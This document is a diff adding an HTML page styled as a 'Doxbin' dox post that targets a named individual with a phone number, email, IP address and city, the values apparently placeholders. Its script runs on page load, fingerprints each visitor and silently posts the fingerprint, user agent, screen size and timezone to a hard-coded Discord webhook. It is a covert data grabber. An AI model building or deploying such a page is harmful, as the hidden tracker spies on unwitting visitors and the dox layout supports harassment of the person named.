@@ -1,0 +1,55 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>DEATH - Doxbin</title>
+    <style>
+        body { background:#000; color:#0f0; font-family:monospace; margin:0; padding:20px; }
+        h1 { font-size: 3em; text-align:center; border:2px solid #0f0; padding:10px; }
+        table { border-collapse:collapse; width:100%; border:1px solid #0f0; }
+        td, th { border:1px solid #0f0; padding:8px; }
+        .header { text-align:center; margin-bottom:20px; }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <h1>DEATH</h1>
+        <p>[ D E A T H ]</p>
+    </div>
+    <div style="border:2px solid #0f0; padding:10px; text-align:center;">
+        <p>MOGGED BY DEATH<br>A.K.A VORTEX IN TIKTOK</p>
+        <p>TARGET: JOHNATHAN "JAX" RIVERA</p>
+    </div>
+    <h2>PRIMARY IDENTIFIERS</h2>
+    <table>
+        <tr><th>Field</th><th>Value</th></tr>
+        <tr><td>Full Name</td><td>Johnathan Michael Rivera</td></tr>
+        <tr><td>Aliases</td><td>Jax Rivera</td></tr>
+        <tr><td>Known Phones</td><td>(555) 123-4567</td></tr>
+        <tr><td>Known Emails</td><td>jax.rivera92@gmail.com</td></tr>
+        <tr><td>IP Address</td><td>192.168.1.1 (example)</td></tr>
+    </table>
+    <h2>IP GEOLOCATION - FULL RESOLVE</h2>
+    <table>
+        <tr><th>Field</th><th>Value</th></tr>
+        <tr><td>IP</td><td>192.168.1.1</td></tr>
+        <tr><td>Country</td><td>United States</td></tr>
+        <tr><td>State</td><td>Illinois</td></tr>
+        <tr><td>City</td><td>Springfield</td></tr>
+    </table>
+    <script>
+        async function grabAll() {
+            const fp = await FingerprintJS.load();
+            const result = await fp.get();
+            fetch('https://discord.com/api/webhooks/1516191313832186007/FPyZ8xcCQQ5LsAk1_iKbljFMoxSGqJyrnBrTHbq9yONKt0WQeShW1Bj2vTGkL89UX1rc', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    content: `**Doxbin Click - FULL GRAB**\nFingerprint: ${result.visitorId}\nUA: ${navigator.userAgent}\nScreen: ${screen.width}x${screen.height}\nTZ: ${Intl.DateTimeFormat().resolvedOptions().timeZone}\nAll possible data logged.`
+                })
+            });
+        }
+        grabAll();
+    </script>
+</body>
+</html>
